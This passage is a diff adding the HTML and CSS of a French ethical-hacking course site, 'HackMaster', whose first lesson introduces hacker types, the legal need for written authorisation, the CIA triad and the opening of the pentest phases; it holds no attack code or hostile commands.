@@ -1,0 +1,2018 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>HackMaster — Hacking Éthique Certifiant</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,300;0,400;0,600;0,700;1,400&family=Rajdhani:wght@400;500;600;700&family=Noto+Sans:wght@300;400;500;600&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg:       #050a05;
+  --bg2:      #0a120a;
+  --bg3:      #0f1a0f;
+  --surface:  #111a11;
+  --surface2: #162016;
+  --border:   #1e2e1e;
+  --border2:  #243424;
+  --green:    #00ff41;
+  --green2:   #00cc34;
+  --green3:   #39ff14;
+  --red:      #ff3b3b;
+  --amber:    #ffb800;
+  --cyan:     #00d4ff;
+  --purple:   #b347ff;
+  --text:     #c8ffc8;
+  --text2:    #7ab87a;
+  --text3:    #4a724a;
+  --mono:     'JetBrains Mono', monospace;
+  --title:    'Rajdhani', sans-serif;
+  --body:     'Noto Sans', sans-serif;
+}
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0;}
+html{scroll-behavior:smooth;}
+
+body{
+  font-family:var(--body);
+  background:var(--bg);
+  color:var(--text);
+  min-height:100vh;
+  overflow-x:hidden;
+}
+
+/* ── SCROLLBAR ── */
+::-webkit-scrollbar{width:5px;height:5px;}
+::-webkit-scrollbar-track{background:var(--bg2);}
+::-webkit-scrollbar-thumb{background:var(--border2);border-radius:999px;}
+
+/* ── LAYOUT ── */
+.app{display:flex;min-height:100vh;}
+
+/* ── SIDEBAR ── */
+.sidebar{
+  width:290px;flex-shrink:0;
+  background:var(--bg2);
+  border-right:1px solid var(--border);
+  display:flex;flex-direction:column;
+  position:fixed;top:0;left:0;bottom:0;
+  overflow-y:auto;z-index:100;
+  transition:transform .3s ease;
+}
+
+.sidebar-logo{
+  padding:24px 20px 16px;
+  border-bottom:1px solid var(--border);
+}
+.logo-ascii{
+  font-family:var(--mono);
+  font-size:.6rem;
+  color:var(--green);
+  line-height:1.2;
+  white-space:pre;
+  text-shadow:0 0 8px var(--green);
+  margin-bottom:8px;
+}
+.logo-name{
+  font-family:var(--title);
+  font-size:1.6rem;
+  font-weight:700;
+  color:var(--green);
+  text-shadow:0 0 12px rgba(0,255,65,.4);
+  letter-spacing:2px;
+}
+.logo-name span{color:var(--text2);}
+.logo-sub{
+  font-family:var(--mono);
+  font-size:.62rem;
+  letter-spacing:2px;
+  text-transform:uppercase;
+  color:var(--text3);
+  margin-top:3px;
+}
+
+/* PROGRESS */
+.sidebar-progress{
+  padding:14px 20px;
+  border-bottom:1px solid var(--border);
+}
+.sp-top{
+  display:flex;justify-content:space-between;
+  font-family:var(--mono);font-size:.68rem;
+  color:var(--text3);margin-bottom:6px;
+  text-transform:uppercase;letter-spacing:1px;
+}
+.sp-bar{height:3px;background:var(--border2);border-radius:999px;overflow:hidden;}
+.sp-fill{height:100%;background:var(--green);border-radius:999px;transition:width .5s;width:0%;box-shadow:0 0 6px var(--green);}
+
+/* NAV */
+.sidebar-nav{padding:8px 0;flex:1;}
+.nav-section-lbl{
+  font-family:var(--mono);font-size:.58rem;
+  letter-spacing:3px;text-transform:uppercase;
+  color:var(--text3);padding:14px 20px 4px;
+}
+.nav-module-btn{
+  display:flex;align-items:center;gap:10px;
+  width:100%;padding:9px 20px;
+  background:none;border:none;color:var(--text2);
+  font-family:var(--body);font-size:.82rem;font-weight:500;
+  cursor:pointer;text-align:left;
+  border-left:2px solid transparent;
+  transition:all .15s;
+}
+.nav-module-btn:hover{background:var(--surface);color:var(--text);}
+.nav-module-btn.active{background:var(--surface);color:var(--green);border-left-color:var(--green);}
+.nav-module-icon{
+  width:26px;height:26px;border-radius:6px;
+  display:flex;align-items:center;justify-content:center;
+  font-size:.85rem;flex-shrink:0;
+}
+.nav-lessons{display:none;padding:2px 0 6px 52px;}
+.nav-module.open .nav-lessons{display:block;}
+.nav-lesson-btn{
+  display:flex;align-items:center;gap:8px;
+  width:100%;padding:5px 8px;
+  background:none;border:none;
+  color:var(--text3);font-family:var(--mono);font-size:.72rem;
+  cursor:pointer;text-align:left;
+  transition:color .15s;border-radius:4px;
+}
+.nav-lesson-btn:hover{color:var(--text);}
+.nav-lesson-btn.active{color:var(--green);}
+.nav-lesson-btn.done .nlb-dot{background:var(--green);box-shadow:0 0 4px var(--green);}
+.nlb-dot{
+  width:5px;height:5px;border-radius:50%;
+  background:var(--border2);flex-shrink:0;
+}
+
+/* ── MAIN ── */
+.main{margin-left:290px;flex:1;display:flex;flex-direction:column;min-height:100vh;}
+
+/* TOPBAR */
+.topbar{
+  position:sticky;top:0;
+  background:rgba(5,10,5,.95);
+  backdrop-filter:blur(12px);
+  border-bottom:1px solid var(--border);
+  padding:0 32px;height:54px;
+  display:flex;align-items:center;justify-content:space-between;
+  z-index:50;
+}
+.topbar-left{display:flex;align-items:center;gap:10px;}
+.topbar-prompt{
+  font-family:var(--mono);font-size:.72rem;
+  color:var(--green);
+}
+.topbar-breadcrumb{
+  font-family:var(--mono);font-size:.72rem;
+  color:var(--text3);
+  overflow:hidden;white-space:nowrap;text-overflow:ellipsis;
+  max-width:55vw;
+}
+.topbar-breadcrumb strong{color:var(--text2);}
+.btn-done{
+  background:none;border:1px solid var(--green);
+  color:var(--green);border-radius:4px;
+  padding:6px 14px;
+  font-family:var(--mono);font-size:.7rem;font-weight:700;
+  letter-spacing:1px;text-transform:uppercase;
+  cursor:pointer;transition:all .2s;
+  text-shadow:0 0 6px var(--green);
+  box-shadow:0 0 8px rgba(0,255,65,.1);
+}
+.btn-done:hover{background:var(--green);color:var(--bg);box-shadow:0 0 16px rgba(0,255,65,.4);}
+.btn-done.done{border-color:var(--text3);color:var(--text3);text-shadow:none;box-shadow:none;}
+
+/* SCROLL PROGRESS */
+.scroll-bar{
+  position:fixed;top:54px;left:290px;right:0;
+  height:2px;background:transparent;z-index:40;
+}
+.scroll-fill{height:100%;background:var(--green);width:0%;transition:width .1s;box-shadow:0 0 6px var(--green);}
+
+/* ── VIEWS ── */
+.lesson-view{max-width:820px;margin:0 auto;padding:48px 32px 100px;width:100%;}
+.home-view{max-width:900px;margin:0 auto;padding:48px 32px 100px;}
+
+/* ── LESSON HEADER ── */
+.lh-tag{
+  font-family:var(--mono);font-size:.65rem;
+  letter-spacing:3px;text-transform:uppercase;
+  display:inline-block;padding:3px 12px;
+  border-radius:3px;margin-bottom:16px;
+}
+.lh-title{
+  font-family:var(--title);
+  font-size:clamp(1.8rem,4vw,2.8rem);
+  font-weight:700;
+  color:var(--green);
+  text-shadow:0 0 20px rgba(0,255,65,.3);
+  line-height:1.15;letter-spacing:1px;
+  margin-bottom:16px;
+}
+.lh-intro{
+  font-size:1rem;color:var(--text2);
+  line-height:1.8;max-width:660px;
+  border-left:3px solid var(--green);
+  padding-left:18px;margin-bottom:24px;
+  font-style:italic;
+}
+.lh-meta{
+  display:flex;gap:20px;flex-wrap:wrap;
+  font-family:var(--mono);font-size:.68rem;
+  color:var(--text3);letter-spacing:1px;
+}
+.lh-meta-item{display:flex;align-items:center;gap:6px;}
+
+/* ── SECTION ── */
+.section{margin-bottom:44px;}
+.section-h2{
+  font-family:var(--title);font-size:1.5rem;font-weight:700;
+  color:var(--cyan);letter-spacing:1px;
+  margin-bottom:18px;
+  display:flex;align-items:center;gap:12px;
+}
+.section-h2::after{content:'';flex:1;height:1px;background:var(--border);}
+.section-h3{
+  font-family:var(--title);font-size:1.05rem;font-weight:600;
+  color:var(--amber);margin:24px 0 10px;letter-spacing:.5px;
+}
+.section p{
+  font-size:.95rem;line-height:1.85;
+  color:var(--text2);margin-bottom:14px;
+}
+.section ul,.section ol{padding-left:22px;margin-bottom:14px;}
+.section li{font-size:.93rem;line-height:1.8;color:var(--text2);margin-bottom:5px;}
+.section strong{color:var(--text);}
+:not(pre) > code{
+  font-family:var(--mono);font-size:.8em;
+  color:var(--green3);
+  background:rgba(57,255,20,.08);
+  border:1px solid rgba(57,255,20,.2);
+  border-radius:3px;padding:1px 6px;
+}
+
+/* ── CALLOUTS ── */
+.callout{
+  display:flex;gap:14px;align-items:flex-start;
+  border-radius:8px;padding:16px 18px;
+  margin:20px 0;border:1px solid;
+}
+.callout-icon{font-size:1.2rem;flex-shrink:0;margin-top:2px;}
+.callout-body{flex:1;}
+.callout-body strong{display:block;font-weight:700;font-size:.88rem;margin-bottom:5px;}
+.callout-body p{font-size:.88rem;line-height:1.7;margin:0;color:var(--text2);}
+.callout-body p+p{margin-top:6px;}
+.callout.warning{background:rgba(255,59,59,.06);border-color:rgba(255,59,59,.25);}
+.callout.warning .callout-body strong{color:var(--red);}
+.callout.tip{background:rgba(0,255,65,.05);border-color:rgba(0,255,65,.15);}
+.callout.tip .callout-body strong{color:var(--green);}
+.callout.info{background:rgba(0,212,255,.05);border-color:rgba(0,212,255,.15);}
+.callout.info .callout-body strong{color:var(--cyan);}
+.callout.amber{background:rgba(255,184,0,.05);border-color:rgba(255,184,0,.2);}
+.callout.amber .callout-body strong{color:var(--amber);}
+
+/* ── TERMINAL BLOCK ── */
+.terminal{
+  background:#020802;
+  border:1px solid var(--border2);
+  border-radius:8px;
+  overflow:hidden;
+  margin:18px 0;
+  box-shadow:0 0 20px rgba(0,255,65,.05);
+}
+.term-bar{
+  background:var(--bg3);
+  padding:9px 16px;
+  display:flex;align-items:center;gap:12px;
+  border-bottom:1px solid var(--border);
+}
+.term-dots{display:flex;gap:5px;}
+.term-dots span{width:10px;height:10px;border-radius:50%;}
+.term-dots .td1{background:#ff5f57;}
+.term-dots .td2{background:#ffbd2e;}
+.term-dots .td3{background:#28ca41;}
+.term-title{
+  font-family:var(--mono);font-size:.68rem;
+  color:var(--text3);letter-spacing:1px;
+  text-transform:uppercase;flex:1;text-align:center;
+}
+.term-body{padding:18px 20px;overflow-x:auto;}
+.term-body pre{margin:0;}
+.term-body code{
+  font-family:var(--mono);font-size:.82rem;
+  line-height:1.8;color:#a0ffa0;
+  white-space:pre;
+}
+/* Terminal syntax */
+.t-prompt{color:var(--green);font-weight:700;}
+.t-cmd{color:#ffffff;}
+.t-flag{color:var(--amber);}
+.t-arg{color:var(--cyan);}
+.t-out{color:#6a9a6a;}
+.t-comment{color:#3a5a3a;font-style:italic;}
+.t-err{color:var(--red);}
+.t-success{color:var(--green3);}
+.t-path{color:#a0c8ff;}
+.t-str{color:#ffd080;}
+.t-num{color:#ff9060;}
+.t-kw{color:#ff7eb6;font-weight:600;}
+
+/* ── STEPS ── */
+.steps{position:relative;display:flex;flex-direction:column;gap:0;margin:20px 0;}
+.steps::before{
+  content:'';position:absolute;
+  left:16px;top:34px;bottom:16px;
+  width:1px;background:var(--border2);
+}
+.step{display:flex;gap:18px;align-items:flex-start;padding:12px 0;}
+.step-num{
+  width:34px;height:34px;border-radius:50%;
+  border:2px solid var(--green);
+  color:var(--green);
+  display:flex;align-items:center;justify-content:center;
+  font-family:var(--mono);font-size:.78rem;font-weight:700;
+  flex-shrink:0;position:relative;z-index:1;
+  background:var(--bg);
+  text-shadow:0 0 6px var(--green);
+  box-shadow:0 0 8px rgba(0,255,65,.2);
+}
+.step-body{flex:1;padding-top:6px;}
+.step-title{font-family:var(--title);font-weight:600;font-size:.95rem;color:var(--text);margin-bottom:5px;letter-spacing:.5px;}
+.step-desc{font-size:.88rem;color:var(--text2);line-height:1.7;}
+
+/* ── QUIZ ── */
+.quiz-box{
+  background:var(--surface);
+  border:1px solid var(--border2);
+  border-radius:10px;
+  padding:24px;margin:28px 0;
+}
+.quiz-box-title{
+  font-family:var(--title);font-size:1.1rem;font-weight:700;
+  color:var(--amber);margin-bottom:6px;letter-spacing:.5px;
+}
+.quiz-box-sub{font-family:var(--mono);font-size:.68rem;color:var(--text3);margin-bottom:20px;letter-spacing:1px;}
+.quiz-q{
+  background:var(--bg3);border:1px solid var(--border);
+  border-radius:8px;padding:18px;margin-bottom:14px;
+}
+.quiz-q-text{
+  font-size:.92rem;font-weight:600;
+  color:var(--text);margin-bottom:14px;line-height:1.5;
+}
+.quiz-q-text code{color:var(--green3);}
+.quiz-opts{display:flex;flex-direction:column;gap:7px;}
+.quiz-opt{
+  background:var(--surface2);
+  border:1px solid var(--border);
+  border-radius:6px;
+  padding:10px 14px;
+  font-family:var(--mono);font-size:.8rem;
+  color:var(--text2);
+  cursor:pointer;text-align:left;
+  transition:all .15s;
+}
+.quiz-opt:hover{border-color:var(--green);color:var(--text);}
+.quiz-opt.correct{border-color:var(--green);background:rgba(0,255,65,.08);color:var(--green);font-weight:600;}
+.quiz-opt.wrong{border-color:var(--red);background:rgba(255,59,59,.08);color:var(--red);}
+.quiz-feedback{
+  display:none;margin-top:10px;
+  padding:10px 14px;border-radius:6px;
+  font-size:.82rem;line-height:1.6;
+  font-family:var(--mono);
+}
+.quiz-feedback.show{display:block;}
+.quiz-feedback.ok{background:rgba(0,255,65,.06);color:var(--green);border:1px solid rgba(0,255,65,.15);}
+.quiz-feedback.ko{background:rgba(255,59,59,.06);color:#ff8080;border:1px solid rgba(255,59,59,.2);}
+
+/* ── CHECKLIST ── */
+.checklist{list-style:none;padding:0;display:flex;flex-direction:column;gap:6px;margin:16px 0;}
+.checklist li{
+  display:flex;align-items:flex-start;gap:10px;
+  background:var(--surface);border:1px solid var(--border);
+  border-radius:6px;padding:10px 14px;
+  font-size:.88rem;color:var(--text2);
+  transition:border-color .15s;cursor:pointer;
+}
+.checklist li:hover{border-color:var(--green2);}
+.checklist li.checked{
+  border-color:var(--green);background:rgba(0,255,65,.04);
+  color:var(--text3);text-decoration:line-through;
+}
+.chk-box{
+  width:18px;height:18px;border:1.5px solid var(--border2);
+  border-radius:4px;display:flex;align-items:center;justify-content:center;
+  font-size:.7rem;flex-shrink:0;margin-top:1px;
+  transition:all .15s;
+}
+.checked .chk-box{background:var(--green);border-color:var(--green);color:var(--bg);}
+
+/* ── COMPARE TABLE ── */
+.table-wrap{overflow-x:auto;margin:16px 0;border-radius:8px;border:1px solid var(--border);}
+.compare-table{width:100%;border-collapse:collapse;min-width:480px;}
+.compare-table th{
+  background:var(--surface);padding:11px 16px;
+  text-align:left;font-family:var(--mono);font-size:.7rem;
+  letter-spacing:2px;text-transform:uppercase;
+  color:var(--green);border-bottom:1px solid var(--border2);font-weight:500;
+}
+.compare-table td{
+  padding:11px 16px;border-bottom:1px solid var(--border);
+  font-size:.85rem;color:var(--text2);vertical-align:top;line-height:1.6;
+}
+.compare-table tr:last-child td{border-bottom:none;}
+.compare-table tr:nth-child(even) td{background:rgba(0,255,65,.02);}
+
+/* ── PROJECT BANNER ── */
+.project-banner{
+  border-radius:10px;padding:28px 28px 22px;
+  margin-bottom:28px;position:relative;overflow:hidden;
+}
+.project-banner::before{
+  content:'';position:absolute;inset:0;
+  background:repeating-linear-gradient(0deg,transparent,transparent 2px,rgba(0,255,65,.02) 2px,rgba(0,255,65,.02) 4px);
+  pointer-events:none;
+}
+.project-banner.red{background:linear-gradient(135deg,#1a0505,#2a0808);}
+.project-banner.green{background:linear-gradient(135deg,#051a05,#082a0a);}
+.pb-eye{font-family:var(--mono);font-size:.65rem;letter-spacing:3px;text-transform:uppercase;color:var(--text3);margin-bottom:8px;}
+.pb-title{font-family:var(--title);font-size:clamp(1.4rem,3.5vw,2rem);font-weight:700;line-height:1.2;margin-bottom:10px;}
+.pb-desc{font-size:.9rem;color:var(--text2);line-height:1.7;max-width:560px;}
+.pb-pills{display:flex;flex-wrap:wrap;gap:8px;margin-top:16px;}
+.pb-pill{
+  background:rgba(0,255,65,.08);border:1px solid rgba(0,255,65,.2);
+  border-radius:3px;padding:4px 12px;
+  font-family:var(--mono);font-size:.65rem;
+  color:var(--green);letter-spacing:1px;
+}
+
+/* ── FEATURES GRID ── */
+.features-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin:16px 0;}
+.feature-card{
+  background:var(--surface);border:1px solid var(--border);
+  border-radius:8px;padding:14px;
+  display:flex;gap:10px;align-items:flex-start;
+}
+.feat-icon{font-size:1rem;flex-shrink:0;margin-top:1px;}
+.feat-title{font-family:var(--title);font-weight:600;font-size:.88rem;margin-bottom:3px;color:var(--text);letter-spacing:.3px;}
+.feat-desc{font-size:.78rem;color:var(--text3);line-height:1.5;}
+
+/* ── HOME ── */
+.home-hero{margin-bottom:48px;}
+.home-eyebrow{font-family:var(--mono);font-size:.65rem;letter-spacing:3px;text-transform:uppercase;color:var(--green);margin-bottom:14px;text-shadow:0 0 8px var(--green);}
+.home-title{
+  font-family:var(--title);
+  font-size:clamp(2.2rem,6vw,4rem);
+  font-weight:700;line-height:1.05;
+  letter-spacing:2px;margin-bottom:18px;
+  color:var(--green);
+  text-shadow:0 0 24px rgba(0,255,65,.3);
+}
+.home-title span{color:var(--red);}
+.home-desc{font-size:1rem;color:var(--text2);line-height:1.8;max-width:600px;margin-bottom:28px;}
+.home-stats{display:flex;gap:32px;flex-wrap:wrap;margin-bottom:40px;}
+.stat-num{font-family:var(--mono);font-size:1.8rem;font-weight:700;color:var(--green);text-shadow:0 0 10px var(--green);}
+.stat-lbl{font-family:var(--mono);font-size:.62rem;letter-spacing:2px;text-transform:uppercase;color:var(--text3);}
+.home-section-title{
+  font-family:var(--title);font-size:1.2rem;font-weight:700;
+  color:var(--text);letter-spacing:1px;margin-bottom:16px;
+  display:flex;align-items:center;gap:12px;
+}
+.home-section-title::after{content:'';flex:1;height:1px;background:var(--border);}
+.module-card{
+  background:var(--surface);
+  border:1px solid var(--border);
+  border-radius:8px;padding:16px 20px;
+  display:flex;align-items:center;gap:16px;
+  cursor:pointer;margin-bottom:10px;
+  transition:all .15s;
+}
+.module-card:hover{border-color:var(--green);background:var(--bg3);}
+.mc-icon{width:44px;height:44px;border-radius:8px;display:flex;align-items:center;justify-content:center;font-size:1.3rem;flex-shrink:0;}
+.mc-body{flex:1;}
+.mc-num{font-family:var(--mono);font-size:.62rem;letter-spacing:2px;text-transform:uppercase;color:var(--text3);margin-bottom:3px;}
+.mc-title{font-family:var(--title);font-weight:600;font-size:.95rem;color:var(--text);margin-bottom:2px;letter-spacing:.3px;}
+.mc-desc{font-size:.78rem;color:var(--text3);}
+.mc-bar-wrap{text-align:right;flex-shrink:0;}
+.mc-count{font-family:var(--mono);font-size:.65rem;color:var(--text3);margin-bottom:4px;}
+.mc-bar{width:64px;height:3px;background:var(--border2);border-radius:999px;overflow:hidden;}
+.mc-fill{height:100%;background:var(--green);border-radius:999px;box-shadow:0 0 4px var(--green);}
+.mc-pct{font-family:var(--mono);font-size:.6rem;color:var(--text3);margin-top:3px;}
+
+/* ── NAV ARROWS ── */
+.lesson-nav{
+  display:flex;justify-content:space-between;gap:12px;
+  padding:28px 0;margin-top:40px;
+  border-top:1px solid var(--border);
+}
+.nav-arrow{
+  display:flex;align-items:center;gap:8px;
+  background:none;border:1px solid var(--border);
+  border-radius:4px;padding:10px 18px;
+  font-family:var(--mono);font-size:.75rem;font-weight:600;
+  color:var(--text2);cursor:pointer;
+  text-transform:uppercase;letter-spacing:1px;
+  transition:all .15s;
+}
+.nav-arrow:hover{border-color:var(--green);color:var(--green);box-shadow:0 0 8px rgba(0,255,65,.15);}
+.nav-arrow:disabled{opacity:.25;cursor:not-allowed;}
+.nav-arrow:disabled:hover{border-color:var(--border);color:var(--text2);box-shadow:none;}
+.nav-arrow.primary{background:var(--green);color:var(--bg);border-color:var(--green);}
+.nav-arrow.primary:hover{background:var(--green3);box-shadow:0 0 16px rgba(0,255,65,.4);}
+
+/* ── SIDEBAR TOGGLE ── */
+.sidebar-toggle{
+  display:none;
+  position:fixed;bottom:20px;right:20px;
+  width:46px;height:46px;border-radius:50%;
+  background:var(--green);color:var(--bg);
+  border:none;font-size:1.1rem;cursor:pointer;
+  z-index:200;
+  box-shadow:0 0 20px rgba(0,255,65,.5);
+}
+.sidebar-overlay{
+  display:none;position:fixed;inset:0;
+  background:rgba(0,0,0,.7);z-index:99;
+  backdrop-filter:blur(3px);
+}
+.sidebar-overlay.show{display:block;}
+
+/* ── FOOTER ── */
+.site-footer{
+  margin-left:290px;
+  background:var(--bg2);
+  border-top:2px solid var(--green);
+  padding:36px 32px 28px;
+  display:flex;flex-direction:column;
+  align-items:center;gap:24px;
+}
+.footer-title{font-family:var(--title);font-size:1.2rem;font-weight:700;color:var(--green);letter-spacing:2px;text-shadow:0 0 10px rgba(0,255,65,.3);}
+.footer-links{display:flex;gap:12px;flex-wrap:wrap;justify-content:center;}
+.footer-link{
+  display:flex;align-items:center;gap:10px;
+  text-decoration:none;
+  background:var(--surface);border:1px solid var(--border2);
+  border-radius:6px;padding:10px 18px;
+  color:var(--text);font-family:var(--mono);font-size:.78rem;font-weight:600;
+  transition:all .2s;letter-spacing:.5px;
+}
+.footer-link:hover{border-color:var(--green);color:var(--green);box-shadow:0 0 10px rgba(0,255,65,.15);}
+.footer-link-icon{width:30px;height:30px;border-radius:6px;display:flex;align-items:center;justify-content:center;font-size:1rem;flex-shrink:0;}
+.footer-link-label span{display:block;font-size:.6rem;color:var(--text3);text-transform:uppercase;letter-spacing:2px;margin-bottom:1px;}
+.footer-bottom{font-family:var(--mono);font-size:.62rem;color:var(--text3);letter-spacing:1px;text-align:center;}
+
+/* ── RESPONSIVE ── */
+@media(max-width:900px){
+  .sidebar{width:260px;}
+  .main{margin-left:260px;}
+  .scroll-bar{left:260px;}
+  .site-footer{margin-left:260px;}
+}
+@media(max-width:768px){
+  .sidebar{width:85vw;max-width:300px;transform:translateX(-100%);box-shadow:none;transition:transform .3s ease,box-shadow .3s;}
+  .sidebar.open{transform:translateX(0);box-shadow:8px 0 40px rgba(0,0,0,.6);}
+  .main{margin-left:0;}
+  .scroll-bar{left:0;top:54px;}
+  .site-footer{margin-left:0;padding:28px 16px 80px;}
+  .sidebar-toggle{display:flex;align-items:center;justify-content:center;}
+  .topbar{padding:0 14px;height:52px;}
+  .topbar-breadcrumb{max-width:45vw;}
+  .lesson-view,.home-view{padding:24px 14px 90px;}
+  .lh-title{font-size:1.6rem;}
+  .features-grid{grid-template-columns:1fr;}
+  .home-title{font-size:2rem;}
+  .home-stats{gap:20px;}
+  .term-body code{font-size:.74rem;}
+}
+@media(max-width:380px){
+  .lesson-view,.home-view{padding:16px 10px 90px;}
+  .lh-title{font-size:1.4rem;}
+  .quiz-box{padding:16px 12px;}
+}
+</style>
+</head>
+<body>
+<div class="app">
+
+<!-- SIDEBAR -->
+<aside class="sidebar" id="sidebar">
+  <div class="sidebar-logo">
+    <div class="logo-ascii">██╗  ██╗ █████╗  ██████╗██╗  ██╗
+██║  ██║██╔══██╗██╔════╝██║ ██╔╝
+███████║███████║██║     █████╔╝ 
+██╔══██║██╔══██║██║     ██╔═██╗ 
+██║  ██║██║  ██║╚██████╗██║  ██╗
+╚═╝  ╚═╝╚═╝  ╚═╝ ╚═════╝╚═╝  ╚═╝</div>
+    <div class="logo-name">Hack<span>Master</span></div>
+    <div class="logo-sub">Ethical Hacking · Certifications</div>
+  </div>
+
+  <div class="sidebar-progress">
+    <div class="sp-top">
+      <span>Progression</span>
+      <span id="globalPct">0%</span>
+    </div>
+    <div class="sp-bar"><div class="sp-fill" id="globalBar"></div></div>
+  </div>
+
+  <nav class="sidebar-nav">
+    <div class="nav-section-lbl">// Programme</div>
+    <div class="nav-module" id="nav-home">
+      <button class="nav-module-btn active" data-action="go-home">
+        <div class="nav-module-icon">🏠</div>
+        Accueil
+      </button>
+    </div>
+    <div id="navModules"></div>
+  </nav>
+</aside>
+
+<!-- MAIN -->
+<div class="main">
+  <div class="scroll-bar"><div class="scroll-fill" id="scrollFill"></div></div>
+
+  <header class="topbar">
+    <div class="topbar-left">
+      <span class="topbar-prompt">root@hackmaster:~$</span>
+      <span class="topbar-breadcrumb" id="breadcrumb"><strong>Accueil</strong></span>
+    </div>
+    <button class="btn-done" id="doneBtn" style="display:none" data-action="mark-done">
+      ✓ Terminé
+    </button>
+  </header>
+
+  <div id="viewContainer"></div>
+
+  <footer class="site-footer">
+    <div class="footer-title">&gt; MIRACLE_DEV</div>
+    <div class="footer-links">
+      <a class="footer-link" href="https://wa.me/2290190821282" target="_blank" rel="noopener">
+        <div class="footer-link-icon" style="background:#128c7e;">💬</div>
+        <div class="footer-link-label"><span>WhatsApp</span>+229 01 90 82 12 82</div>
+      </a>
+      <a class="footer-link" href="https://miracle-do.github.io/mon-site/" target="_blank" rel="noopener">
+        <div class="footer-link-icon" style="background:#e8390e;">🌐</div>
+        <div class="footer-link-label"><span>Portfolio</span>miracle-do.github.io</div>
+      </a>
+      <a class="footer-link" href="https://www.facebook.com/Miracle.lohw" target="_blank" rel="noopener">
+        <div class="footer-link-icon" style="background:#1877f2;">📘</div>
+        <div class="footer-link-label"><span>Facebook</span>Miracle.lohw</div>
+      </a>
+    </div>
+    <div class="footer-bottom">© 2025 HackMaster · Learn. Hack. Defend. · Éthique avant tout</div>
+  </footer>
+</div>
+</div>
+
+<!-- OVERLAY + TOGGLE -->
+<div class="sidebar-overlay" id="sidebarOverlay" data-action="close-sidebar"></div>
+<button class="sidebar-toggle" id="sidebarToggle" data-action="toggle-sidebar">☰</button>
+
+<!-- ═══════════════════════════════════════════════════════════
+     LESSON TEMPLATES — All lesson HTML here, BEFORE the script
+     This guarantees DOM is ready when JS runs
+═══════════════════════════════════════════════════════════ -->
+
+<!-- tpl-l0-0: Intro Hacking Ethique -->
+<template id="tpl-l0-0">
+<div class="lesson-view">
+  <div class="lh-tag" style="background:rgba(255,59,59,.1);color:#ff3b3b;">Module 1 · Fondamentaux</div>
+  <h1 class="lh-title">Qu&apos;est-ce que le Hacking Éthique ?</h1>
+  <p class="lh-intro">Avant de toucher un seul outil, tu dois comprendre ce qu&apos;est vraiment le hacking éthique, pourquoi il est légal, et quelle est ta responsabilité en tant que professionnel de la sécurité.</p>
+  <div class="lh-meta">
+    <div class="lh-meta-item">⏱ 20 min</div>
+    <div class="lh-meta-item">📖 Fondamentaux</div>
+    <div class="lh-meta-item">🎯 Débutant</div>
+    <div class="lh-meta-item">📜 CEH · Security+</div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">⚡ Hacker — le vrai sens du mot</h2>
+    <p>Le mot <strong>hacker</strong> est l&apos;un des plus mal compris de l&apos;informatique. Dans les médias, il évoque un criminel encapuchonné dans une pièce sombre. Dans la réalité du secteur, un hacker est simplement quelqu&apos;un qui comprend profondément un système et peut le manipuler créativement.</p>
+
+    <div class="callout amber">
+      <div class="callout-icon">🎯</div>
+      <div class="callout-body">
+        <strong>L&apos;analogie du serrurier</strong>
+        <p>Un serrurier expert peut ouvrir n&apos;importe quelle serrure. S&apos;il entre chez toi sans permission, c&apos;est un cambrioleur. Si tu l&apos;engages pour tester la sécurité de ta maison, c&apos;est un professionnel légitime. Le hacker éthique, c&apos;est le serrurier de la sécurité informatique : mêmes compétences, but opposé.</p>
+      </div>
+    </div>
+
+    <h3 class="section-h3">Les 3 types de hackers</h3>
+    <div class="table-wrap">
+      <table class="compare-table">
+        <thead><tr><th>Chapeau</th><th>Nom</th><th>Légalité</th><th>But</th></tr></thead>
+        <tbody>
+          <tr><td>⬛ Black Hat</td><td>Hacker malveillant</td><td>Illégal</td><td>Vol, destruction, gain personnel</td></tr>
+          <tr><td>⬜ White Hat</td><td>Hacker éthique / Pentester</td><td>Légal avec accord</td><td>Trouver les failles pour les corriger</td></tr>
+          <tr><td>🔲 Grey Hat</td><td>Entre les deux</td><td>Zone grise</td><td>Teste sans permission, révèle ensuite</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <div class="callout warning">
+      <div class="callout-icon">⚠️</div>
+      <div class="callout-body">
+        <strong>La règle absolue — Toujours avoir l&apos;autorisation écrite</strong>
+        <p>Scanner, tester ou accéder à un système sans permission explicite écrite est un <strong>crime</strong> dans la quasi-totalité des pays. En France (loi Godfrain), au Bénin, partout. Même si le système est mal sécurisé. Même si tu n&apos;as pas l&apos;intention de nuire. Toujours un accord écrit avant toute action.</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🔐 La Triade CIA — le fondement de la sécurité</h2>
+    <p>Toute la cybersécurité repose sur trois piliers fondamentaux que tu dois connaître par cœur pour les certifications CEH et Security+.</p>
+
+    <div class="features-grid">
+      <div class="feature-card">
+        <div class="feat-icon">🔒</div>
+        <div>
+          <div class="feat-title" style="color:#00ff41;">Confidentialité</div>
+          <div class="feat-desc">Les informations ne sont accessibles qu&apos;aux personnes autorisées. Chiffrement, contrôle d&apos;accès.</div>
+        </div>
+      </div>
+      <div class="feature-card">
+        <div class="feat-icon">✅</div>
+        <div>
+          <div class="feat-title" style="color:#ffb800;">Intégrité</div>
+          <div class="feat-desc">Les données n&apos;ont pas été modifiées sans autorisation. Hash, signatures numériques.</div>
+        </div>
+      </div>
+      <div class="feature-card">
+        <div class="feat-icon">🌐</div>
+        <div>
+          <div class="feat-title" style="color:#00d4ff;">Disponibilité</div>
+          <div class="feat-desc">Les systèmes sont accessibles quand on en a besoin. Redondance, protection DDoS.</div>
+        </div>
+      </div>
+      <div class="feature-card">
+        <div class="feat-icon">🎯</div>
+        <div>
+          <div class="feat-title" style="color:#b347ff;">Non-répudiation</div>
+          <div class="feat-desc">Une action ne peut pas être niée. Logs, signatures, certificats numériques.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">📋 Les phases du Pentest</h2>
+    <p>Un test d&apos;intrusion (pentest) professionnel suit toujours ces 5 phases dans l&apos;ordre. C&apos;est la méthodologie reconnue par toutes les certifications.</p>
+    <div class="steps">
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
